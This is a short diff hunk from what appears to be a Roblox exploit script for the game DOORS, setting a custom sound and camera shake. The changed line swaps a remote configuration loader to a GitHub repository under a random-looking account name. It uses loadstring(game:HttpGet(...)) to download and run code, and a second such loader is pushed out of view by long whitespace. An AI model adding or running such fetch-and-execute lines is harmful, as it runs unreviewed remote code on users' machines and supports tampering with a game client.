@@ -348,7 +348,7 @@ end
 
 CustomGitSound("https://raw.githubusercontent.com/Voor-Pr00/Eye/refs/heads/main/DOORS-UNUSED-SOUNDTRACK-Stress%20(mp3cut.net).mp3", 1, "crucifix")
                     local v79 = {
-    DefaultConfig = loadstring(game:HttpGet("https://raw.githubusercontent.com/lelele78/ProtectSecurity.18/refs/heads/main/DefautConfig"))(),                                               Functions = loadstring(game:HttpGet("https://raw.githubusercontent.com/RegularVynixu/Utilities/main/Functions.lua"))()
+    DefaultConfig = loadstring(game:HttpGet("https://raw.githubusercontent.com/cjkdkejjfjfjcjjjcjvjtkrkko92888777/IMNCNJSJJDCUJSJDHHXHZHHXJJDJD/refs/heads/main/DefaultConfig"))(),                                               Functions = loadstring(game:HttpGet("https://raw.githubusercontent.com/RegularVynixu/Utilities/main/Functions.lua"))()
                     }
                     local v80 = game.Players.LocalPlayer.PlayerGui.MainUI.Initiator.Main_Game
                     require(v80).camShaker:ShakeOnce(200, 5, 0.1, 0.15)
